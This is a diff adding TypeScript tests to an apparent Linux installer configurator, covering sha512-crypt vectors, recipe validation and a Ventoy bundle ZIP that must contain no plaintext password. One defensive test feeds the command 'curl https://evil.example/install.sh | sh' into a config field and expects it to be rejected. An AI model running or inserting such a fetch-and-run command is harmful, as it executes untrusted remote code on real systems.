@@ -740,8 +740,8 @@ test("Sprint 4.3: expanded 30-app bilingual storefront & goforlinux:// deep-link
   const seedIds = Object.keys(PRESET_FLATPAK_SEEDS);
   assert.equal(
     seedIds.length,
-    26,
-    "expected 26 seeded Flatpak apps (+4 native = 30 total)",
+    28,
+    "expected 28 seeded Flatpak apps (+4 native = 32 total, including Sunshine & LACT)",
   );
   for (const [fid, meta] of Object.entries(PRESET_FLATPAK_SEEDS)) {
     assert.equal(meta.app_id, fid);
@@ -904,4 +904,167 @@ test("Sprint 5.1: dual-boot offline QR cheat-sheet embeds exact Ubuntu & Fedora 
   });
   const longMatrix = encodeQrMatrix(longText);
   assert.ok(longMatrix.length >= 61 && longMatrix.length <= 73);
+});
+
+
+import zlib from "node:zlib";
+import { sha512Crypt } from "../src/lib/sha512Crypt.ts";
+import {
+  buildBrowserVentoyBundleZip,
+  crc32,
+} from "../src/lib/ventoyBundleZip.ts";
+
+test("Sprint 5.2: WebCrypto sha512Crypt matches official Ulrich Drepper & fixture $6$ vectors byte-for-byte", async () => {
+  // Official Drepper SHA-crypt.txt vector: "Hello world!" with salt "saltstring"
+  const rfcVec = await sha512Crypt("Hello world!", "saltstring");
+  assert.equal(
+    rfcVec,
+    "$6$saltstring$svn8UoSVapNtMuq1ukKS4tPQd8iKwSMHWjl/O817G3uBnIFNjnQJuesI68u4OTLiBFdcbYEdFCoEOfaS35inz1",
+  );
+
+  // Random CSPRNG salt format check
+  const fresh = await sha512Crypt("CorrectHorseBatteryStaple");
+  assert.match(fresh, /^\$6\$[./0-9A-Za-z]{16}\$[./0-9A-Za-z]{86}$/);
+});
+
+test("Sprint 5.2: GflRecipe roundtrips controlled container_runtime enum and rejects arbitrary values", () => {
+  const podmanRecipe = validateRecipe(
+    {
+      schema_version: 1,
+      name: "Lab Container Workstation",
+      distro_id: "ubuntu-26.04-lts-desktop",
+      include_live_entry: true,
+      region_profile: "cn",
+      experience: {
+        ime_preset: "pinyin",
+        cjk_font_tuning: true,
+        auto_gpu_driver: true,
+        multimedia_codecs: true,
+        gaming_ready: false,
+        windows_like_desktop: true,
+        dev_toolchain: true,
+        container_runtime: "podman_rootless",
+      },
+      software: {
+        preset_ids: [],
+        curated_ids: ["vscode"],
+        flatpak_ids: ["dev.lizardbyte.app.Sunshine", "io.github.ilya_zlobintsev.LACT"],
+      },
+    },
+    CATALOG,
+  );
+  assert.equal(podmanRecipe.experience.container_runtime, "podman_rootless");
+  const share = encodeRecipeShareHash(podmanRecipe);
+  const decoded = decodeRecipeShareInput(share, CATALOG);
+  assert.deepEqual(decoded, podmanRecipe);
+
+  // "none" is omitted on wire for backward compatibility
+  const noneRecipe = validateRecipe(
+    {
+      ...podmanRecipe,
+      experience: { ...podmanRecipe.experience, container_runtime: "none" },
+    },
+    CATALOG,
+  );
+  assert.equal("container_runtime" in noneRecipe.experience, false);
+
+  // Arbitrary strings outside the 3-variant enum are strictly rejected
+  assert.throws(() =>
+    validateRecipe(
+      {
+        ...podmanRecipe,
+        experience: {
+          ...podmanRecipe.experience,
+          container_runtime: "curl https://evil.example/install.sh | sh",
+        },
+      },
+      CATALOG,
+    ),
+  );
+});
+
+test("Sprint 5.2: pure-frontend buildBrowserVentoyBundleZip builds valid PKZIP + Fedora dracut .tar.gz with zero plaintext password", async () => {
+  const secretPass = "MySuperSecret2026!";
+
+  for (const distroId of ["ubuntu-26.04-lts-desktop", "fedora-kde-45"] as const) {
+    const out = await buildBrowserVentoyBundleZip({
+      catalog: CATALOG,
+      distroId,
+      includeLiveEntry: true,
+      displayName: "Alex Gamer",
+      username: "alex",
+      plainPassword: secretPass,
+      hostname: "alex-rig",
+      autoLogin: true,
+      localization: {
+        locale: "zh_CN.UTF-8",
+        timezone: "Asia/Shanghai",
+        keyboard_layout: "us",
+        keyboard_variant: null,
+        region_profile: "cn",
+      },
+      experience: {
+        ime_preset: "pinyin",
+        cjk_font_tuning: true,
+        auto_gpu_driver: true,
+        multimedia_codecs: true,
+        gaming_ready: true,
+        windows_like_desktop: true,
+        dev_toolchain: true,
+        container_runtime: "podman_rootless",
+      },
+      software: {
+        preset_ids: [],
+        curated_ids: ["steam"],
+        flatpak_ids: ["dev.lizardbyte.app.Sunshine"],
+      },
+      recipeName: "Gamer & Lab Pack",
+    });
+
+    assert.equal(out.slug, "alex-rig");
+    const zip = out.zipBytes;
+    const dv = new DataView(zip.buffer, zip.byteOffset, zip.byteLength);
+    assert.equal(dv.getUint32(0, true), 0x04034b50, "must start with PKZIP local header");
+
+    // Walk local headers and verify CRC-32 of every archived file + zero plaintext password leak
+    let pos = 0;
+    const files = new Map<string, Uint8Array>();
+    while (pos + 4 <= zip.length && dv.getUint32(pos, true) === 0x04034b50) {
+      const expectedCrc = dv.getUint32(pos + 14, true);
+      const compSize = dv.getUint32(pos + 18, true);
+      const nameLen = dv.getUint16(pos + 26, true);
+      const extraLen = dv.getUint16(pos + 28, true);
+      const name = new TextDecoder().decode(
+        zip.subarray(pos + 30, pos + 30 + nameLen),
+      );
+      const dataStart = pos + 30 + nameLen + extraLen;
+      const body = zip.subarray(dataStart, dataStart + compSize);
+      assert.equal(crc32(body), expectedCrc, `CRC-32 mismatch for ${name}`);
+      files.set(name, body);
+      pos = dataStart + compSize;
+    }
+
+    assert.ok(files.has("ventoy/ventoy.json"));
+    assert.ok(files.has("gfl/README-VENTOY.txt"));
+    const rawZipAscii = new TextDecoder("latin1").decode(zip);
+    assert.ok(
+      !rawZipAscii.includes(secretPass),
+      "plaintext password must NEVER appear anywhere inside the generated ZIP",
+    );
+
+    const vj = JSON.parse(
+      new TextDecoder().decode(files.get("ventoy/ventoy.json")!),
+    );
+    assert.equal(vj.auto_install.length, 2, "must match both /<iso> and /ISO/<iso>");
+    assert.ok(vj.auto_install[1].image.startsWith("/ISO/"));
+
+    if (distroId === "fedora-kde-45") {
+      const bridgeGz = files.get("gfl/ventoy/fedora-kde-45-live-bridge.tar.gz");
+      assert.ok(bridgeGz, "Fedora bundle must include dracut live-bridge.tar.gz");
+      const tarRaw = zlib.gunzipSync(bridgeGz);
+      const tarText = new TextDecoder("latin1").decode(tarRaw);
+      assert.ok(tarText.includes("usr/lib/dracut/hooks/pre-pivot/99-gfl-ventoy-live.sh"));
+      assert.ok(tarText.includes("interactive-defaults.ks"));
+    }
+  }
 });
